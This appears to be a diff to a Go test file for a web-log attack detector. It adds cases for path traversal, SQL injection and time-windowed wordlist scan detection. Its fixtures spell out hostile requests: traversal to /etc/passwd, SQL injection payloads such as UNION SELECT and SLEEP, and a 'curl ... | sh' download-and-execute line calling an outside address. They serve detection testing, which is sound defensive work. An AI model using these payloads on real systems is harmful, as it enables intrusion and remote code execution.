@@ -7,6 +7,9 @@ import (
 	"testing"
 )
 
+// union is the request of an injected query that requestCases holds.
+const union = `2026-09-08T03:41:00Z 203.0.113.77 GET 500 /search?q=1' UNION ALL SELECT NULL,NULL-- -`
+
 // requestCases are requests of a log, each written as weblog.Request.String
 // writes it, on documentation addresses. They also feed the corpus.
 //
@@ -23,9 +26,13 @@ var requestCases = []struct {
 	{`2026-09-08T03:21:15Z 203.0.113.77 GET 200 /view?f=a b ../../etc/hosts`, []string{"PathTraversalRequest"}},
 	{`2026-09-08T03:21:16Z 198.51.100.20 GET 200 /files/report..pdf`, nil},
 	{`2026-09-08T03:21:17Z 198.51.100.20 GET 200 /files/v1..2/notes.txt`, nil},
+	{`2026-09-08T03:21:18Z 198.51.100.23 GET 200 /wiki/Relative_path?see=../`, nil},
+	{`2026-09-08T03:21:19Z 198.51.100.23 GET 200 /docs/a/../b/index.html`, nil},
+	{`2026-09-08T03:21:20Z 203.0.113.77 GET 200 /download?f=..%2F../etc/hosts`, []string{"PathTraversalRequest"}},
+	{`- 203.0.113.77 GET 200 /dl?f=../../etc/passwd`, []string{"PathTraversalRequest"}},
 	{`cat ../../etc/hosts`, nil},
 
-	{`2026-09-08T03:41:00Z 203.0.113.77 GET 500 /search?q=1' UNION ALL SELECT NULL,NULL-- -`, []string{"SqlInjectionRequest"}},
+	{union, []string{"SqlInjectionRequest"}},
 	{`2026-09-08T03:41:01Z 203.0.113.77 GET 200 /item?id=1 AND 5361=5361`, []string{"SqlInjectionRequest"}},
 	{`2026-09-08T03:41:02Z 203.0.113.77 GET 200 /item?id=1 OR NOT 7488=7488`, []string{"SqlInjectionRequest"}},
 	{`2026-09-08T03:41:03Z 203.0.113.77 GET 200 /item?id=1' AND SLEEP(5)-- -`, []string{"SqlInjectionRequest"}},
@@ -38,9 +45,18 @@ var requestCases = []struct {
 	{`2026-09-08T03:41:10Z 198.51.100.20 GET 200 /search?q=union station`, nil},
 	{`2026-09-08T03:41:11Z 198.51.100.20 GET 200 /search?q=rock and roll`, nil},
 	{`2026-09-08T03:41:12Z 198.51.100.20 GET 200 /docs/select-a-plan`, nil},
+	{`2026-09-08T04:01:00Z 198.51.100.20 GET 200 /docs/search?q=how to write union select query`, nil},
+	{`2026-09-08T04:01:01Z 198.51.100.21 GET 200 /forum/search?q=python wait for sleep(5) in loop`, nil},
+	{`2026-09-08T04:01:02Z 198.51.100.22 GET 200 /docs/search?q=where id and 1=1`, nil},
+	{`2026-09-08T04:01:03Z 198.51.100.22 GET 200 /docs/search?q=union all select from a table`, nil},
+	{`2026-09-08T03:41:13Z 203.0.113.77 GET 200 /item?id=1) AND 5361=5361 AND (3830=3830`, []string{"SqlInjectionRequest"}},
+	{`2026-09-08T03:41:14Z 203.0.113.77 GET 200 /item?id=1 RLIKE !SLEEP(5)`, []string{"SqlInjectionRequest"}},
+	{`2026-09-08T03:41:15Z 203.0.113.77 GET 200 /item?id=1 AND 7488=(SELECT 7488 FROM PG_SLEEP(5))`, []string{"SqlInjectionRequest"}},
+	{`2026-09-08T03:41:16Z 203.0.113.77 GET 500 /item?id=1 UNION ALL SELECT 7488,CONCAT(0x71,0x72)-- -`, []string{"SqlInjectionRequest"}},
+	{`- 203.0.113.5 GET 200 /item?id=1 UNION ALL SELECT 1`, []string{"SqlInjectionRequest"}},
 	{`SELECT name FROM users WHERE id = 1 AND 5361=5361`, nil},
 
-	{`2026-09-08T03:10:00Z 203.0.113.77 GET 404 /nice ports,/Trinity.txt.bak`, []string{"NetworkServiceDiscovery"}},
+	{`2026-09-08T03:10:00Z 203.0.113.77 GET 404 /nice ports,/Trinity.txt.bak`, []string{"ServiceProbe"}},
 	{`2026-09-08T03:10:01Z 198.51.100.20 GET 404 /nice-ports/Trinity.txt`, nil},
 
 	{`2026-09-08T03:50:00Z 203.0.113.77 GET 200 /cgi-bin/x?c=curl http://203.0.113.5/x.sh | sh`, []string{"ShellDownloadAndExecute"}},
@@ -61,9 +77,9 @@ func TestDetectRequests(t *testing.T) {
 	}
 }
 
-// A client that misses thirty paths is a scan; a visitor that misses three,
-// one path asked with thirty queries, and thirty clients that miss a path
-// each are not.
+// Thirty paths one client misses within ten minutes of the clock are a scan;
+// three, one path with thirty queries, thirty clients and a day of misses are
+// not. A request with no time is in one window with every other.
 func TestDetectWordlistScan(t *testing.T) {
 	table, err := LoadActivities()
 	if err != nil {
@@ -72,8 +88,12 @@ func TestDetectWordlistScan(t *testing.T) {
 	request := func(client, target string, status int) string {
 		return fmt.Sprintf("2026-09-08T03:12:44Z %s GET %d %s\n", client, status, target)
 	}
-	var scan, visitor, queries, clients, found strings.Builder
+	var scan, visitor, queries, clients, found, window, day, across, timeless strings.Builder
 	for i := range 30 {
+		fmt.Fprintf(&window, "2026-09-08T03:1%d:%02dZ 203.0.113.77 GET 404 /w%d\n", i/3, i, i)
+		fmt.Fprintf(&day, "2026-09-08T%02d:%d0:00Z 203.0.113.77 GET 404 /w%d\n", i*4/5, i%6, i)
+		fmt.Fprintf(&across, "2026-09-08T03:%02d:00Z 203.0.113.77 GET 404 /w%d\n", 5+i/3, i)
+		fmt.Fprintf(&timeless, "- 203.0.113.77 GET 404 /w%d\n", i)
 		scan.WriteString(request("203.0.113.77", fmt.Sprintf("/w%d", i), 404))
 		queries.WriteString(request("203.0.113.77", fmt.Sprintf("/search?q=%d", i), 404))
 		clients.WriteString(request(fmt.Sprintf("198.51.100.%d", i+1), "/favicon.ico", 404))
@@ -92,6 +112,10 @@ func TestDetectWordlistScan(t *testing.T) {
 		{"thirty clients", clients.String(), 0},
 		{"thirty paths found", found.String(), 0},
 		{"a scan beside a visitor", scan.String() + visitor.String(), 30},
+		{"thirty paths within ten minutes", window.String(), 30},
+		{"thirty paths over a day", day.String(), 0},
+		{"thirty paths across two windows", across.String(), 0},
+		{"thirty paths with no time", timeless.String(), 30},
 	} {
 		lines := 0
 		for _, hit := range table.Detect(tt.text) {
@@ -117,15 +141,21 @@ func TestDetectRequestSubjects(t *testing.T) {
 		fmt.Fprintf(&scan, "2026-09-08T03:12:44Z 203.0.113.77 GET 404 /w%d\n", i)
 	}
 	asked := []Subject{{"asked by", "203.0.113.77"}}
+	var timeless strings.Builder
+	for i := range 30 {
+		fmt.Fprintf(&timeless, "- 203.0.113.77 GET 404 /w%d\n", i)
+	}
 	tests := []struct {
 		activity, text string
 		subjects, by   []Subject
 	}{
 		{"PathTraversalRequest", requestCases[0].line, []Subject{{"file", "opt/app/lib/python3.11/site-packages/sitecustomize"}}, asked},
 		{"PathTraversalRequest", requestCases[1].line, []Subject{{"file", `windows\win.ini`}}, asked},
-		{"SqlInjectionRequest", requestCases[9].line, nil, asked},
-		{"NetworkServiceDiscovery", `2026-09-08T03:10:00Z 2001:db8::7 GET 404 /nice ports,/Trinity.txt.bak`, nil, []Subject{{"asked by", "2001:db8::7"}}},
+		{"SqlInjectionRequest", union, nil, asked},
+		{"ServiceProbe", `2026-09-08T03:10:00Z 2001:db8::7 GET 404 /nice ports,/Trinity.txt.bak`, nil, []Subject{{"asked by", "2001:db8::7"}}},
 		{"WordlistScan", scan.String(), nil, asked},
+		{"WordlistScan", timeless.String(), nil, asked},
+		{"PathTraversalRequest", `- - GET 200 /dl?f=../../etc/hosts`, []Subject{{"file", "etc/hosts"}}, nil},
 	}
 	for _, tt := range tests {
 		t.Run(tt.activity, func(t *testing.T) {
@@ -162,7 +192,7 @@ func TestDetectLines(t *testing.T) {
 		want       []int
 	}{
 		{"none", "nothing here\n", nil},
-		{"a request among others", "first\n" + requestCases[0].line + "\nthird\n" + requestCases[9].line + "\n", []int{2, 4}},
+		{"a request among others", "first\n" + requestCases[0].line + "\nthird\n" + union + "\n", []int{2, 4}},
 		{"more than a hit keeps", many.String(), []int{1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14}},
 		{"a command over lines", "first\nuseradd \\\n  -m svc\n", []int{2}},
 	} {
